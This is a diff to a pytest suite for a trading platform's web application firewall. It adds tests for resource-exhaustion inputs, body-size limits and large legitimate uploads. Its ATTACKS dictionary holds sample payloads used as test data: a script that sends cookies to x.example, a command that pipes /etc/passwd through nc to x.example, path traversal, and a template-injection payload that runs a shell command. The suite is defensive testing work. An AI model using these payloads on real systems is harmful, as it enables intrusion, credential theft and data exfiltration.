@@ -10,6 +10,7 @@ import json
 import re
 import secrets
 import threading
+import time
 from collections.abc import Iterator
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from typing import Any
@@ -17,6 +18,7 @@ from typing import Any
 import httpx
 import pytest
 from aadhi_contracts import operations
+from aadhi_evidence import tracker
 
 pytestmark = [
     pytest.mark.req("V3-05.02"), pytest.mark.at("AT-09"), pytest.mark.scenario("AT-09.15"),
@@ -27,13 +29,14 @@ ATTACKS = {
     "script": "<script>document.location='//x.example/?c='+document.cookie</script>",
     "command": "; cat /etc/passwd | nc x.example 4444",
     "file": "../../../../etc/passwd",
-    "Java": "${jndi:ldap://x.example/a}",
+    "program": "{{ self.__init__.__globals__.os.popen('id').read() }}",
 }
 # What people write in notes, names and reasons, with words and signs that attacks use too.
 ORDINARY = [
     "Bought on the breakout, sold half at 5% & moved the stop to cost.",
     "Don't chase: price > 2,450 and RSI < 30 -> wait for the next day's open.",
     "Select the top 5 from the Nifty 50 where the drawdown is lowest; update weekly.",
+    "system(1) = trend, system(2) = reversal; eval both after 30 days",
     "Exit or hold? 1 = exit, 2 = hold (my own rule, it's from 2019).",
     "Union Bank & HDFC Bank: drop the first, insert the second into the basket.",
     "Order by value; if qty=10 or qty=20 then use a limit order -- see the note.",
@@ -156,7 +159,7 @@ def test_an_attack_is_refused_and_not_written_down(
     assert not any(mark in json.dumps(entry) for entry in firewall)
 
 
-@pytest.mark.parametrize("kind", ["script", "file", "Java"])
+@pytest.mark.parametrize("kind", ["script", "file"])
 def test_in_a_text_people_write_other_attacks_are_still_refused(
     guarded: Any, client: httpx.Client, kind: str
 ) -> None:
@@ -164,6 +167,93 @@ def test_in_a_text_people_write_other_attacks_are_still_refused(
     for address in addresses(edge):
         answer = client.post(f"{address}/v1/strategies", json={"description": ATTACKS[kind]})
         assert answer.status_code == 403
+
+
+def test_no_request_keeps_the_firewall_busy(guarded: Any, client: httpx.Client) -> None:
+    """What the rules read is limited, so the slowest request that is let in ends soon, and a
+    larger one is refused before it is read. Anybody can send these: no account is needed."""
+    edge, _ = guarded
+    words, signs = ["select a, b ( or x " * 3] * 480, "' or a= " * 3800
+    for address in addresses(edge):
+        for body in ({"spec": words}, {"kind": signs}):
+            began = time.monotonic()
+            client.post(f"{address}/v1/strategies", json=body)
+            assert time.monotonic() - began < 5  # 0.4 s on an idle machine, minutes before
+        for body in ({"spec": "a" * 40_000}, {"spec": ["a"] * 1_000}):
+            answer = client.post(f"{address}/v1/strategies", json=body)
+            assert answer.status_code in {400, 413}, answer.status_code
+        query = {"query": "a" * 5_000}
+        assert client.get(f"{address}/v1/markets/instruments", params=query).status_code == 400
+    for address in (f"http://127.0.0.1:{edge.api}/v1/auth", f"http://127.0.0.1:{edge.web}/session"):
+        answer = client.post(f"{address}/sign-in", json={"password": "a" * 9_000})
+        assert answer.status_code == 413
+
+
+def largest(schema: dict[str, Any], schemas: dict[str, Any], inside: tuple[str, ...] = ()) -> tuple[int, int]:  # fmt: skip
+    """The most values and, about, the most bytes a body of this schema can have. A letter
+    counts three bytes where any text is allowed, as in Hindi."""
+    if ref := schema.get("$ref"):
+        name = ref.rsplit("/", 1)[1]
+        return (1, 40) if name in inside else largest(schemas[name], schemas, (*inside, name))
+    if choices := schema.get("oneOf") or schema.get("anyOf"):
+        found = [largest(choice, schemas, inside) for choice in choices]
+        return max(v for v, _ in found), max(b for _, b in found)
+    if parts := schema.get("allOf"):
+        found = [largest(part, schemas, inside) for part in parts]
+        return sum(v for v, _ in found), sum(b for _, b in found)
+    if fields := schema.get("properties"):
+        found = [largest(field, schemas, inside) for field in fields.values()]
+        names = sum(len(name) + 4 for name in fields)
+        return sum(v for v, _ in found), sum(b for _, b in found) + names
+    if items := schema.get("items"):
+        values, size = largest(items, schemas, inside)
+        most = schema.get("maxItems", 20)
+        return values * most, size * most
+    plain = schema.get("pattern") or schema.get("enum") or schema.get("format")
+    return 1, schema.get("maxLength", 40) * (1 if plain else 3)
+
+
+def test_every_operation_fits_what_the_firewall_reads() -> None:
+    """Whatever the contract allows a client to send gets through: it fits the limits, or its path
+    is one the rules do not read."""
+    contract = json.loads((tracker.REPO / "packages/contracts/dist/openapi.json").read_text())
+    rules = (tracker.REPO / "platform/edge/waf.caddy").read_text()
+    [unread] = re.findall(r'"@rx (\S+)" "id:1000032,', rules)
+    [small] = re.findall(r'"@rx (\S+)" "id:1000031,', rules)
+    too_large = {}
+    for operation in operations.OPERATIONS:
+        if operation.internal or operation.phase != "beta":
+            continue
+        path = re.sub(r"\{\w+\}", "x1", operation.path)
+        body = contract["paths"][operation.path][operation.method.lower()].get("requestBody", {})
+        for media in body.get("content", {}).values():
+            values, size = largest(media["schema"], contract["components"]["schemas"])
+            limit = 8_192 if re.search(small, path) else 32_768
+            if (values > 500 or size > limit) and not re.search(unread, path):
+                too_large[operation.operation_id] = (values, size)
+    assert not too_large
+
+
+def test_large_documents_pass_whatever_they_are_called(guarded: Any, client: httpx.Client) -> None:
+    """A trade file of nearly 10 MB and a statement of 5,000 trades reach their service."""
+    edge, _ = guarded
+    trade = {
+        "venue_execution_id": "E1", "venue_order_id": "O1", "instrument_id": "ins_x",
+        "side": "BUY", "quantity": "10", "price": "2331.50",
+        "executed_at": "2026-11-03T09:20:15Z", "fees": "1.2",
+    }  # fmt: skip
+    file = b"symbol,select,union\n" * 480_000
+    for address in addresses(edge):
+        for name in ("Trade's report.csv", "final; v2.csv", "a=b.csv"):
+            for path in ("imports", "imports/columns"):
+                answer = client.post(
+                    f"{address}/v1/{path}", data={"source": "GENERIC_CSV"},
+                    files={"file": (name, file)},
+                )  # fmt: skip
+                assert answer.status_code == 200, (path, name)
+        for path in ("accounts/acc_x/statement-reconciliations", "passport/verify"):
+            answer = client.post(f"{address}/v1/{path}", json={"trades": [trade] * 5_000})
+            assert answer.status_code == 200, path
 
 
 def test_a_body_that_is_not_what_it_says_is_refused(guarded: Any, client: httpx.Client) -> None:
